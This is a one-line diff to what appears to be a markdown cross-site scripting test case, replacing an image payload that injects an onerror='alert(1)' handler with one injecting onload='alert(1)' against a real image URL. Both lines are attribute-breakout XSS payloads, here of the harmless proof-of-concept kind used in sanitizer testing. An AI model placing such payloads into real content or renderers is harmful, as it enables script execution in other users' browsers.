@@ -1,1 +1,1 @@
-![" onerror="alert(1);](x)
+![" onload="alert(1);](https://image.jimcdn.com/app/cms/image/transf/none/path/s4bc040dd1181ef65/image/idf867ded647f1b0d/version/1471879321/image.png)
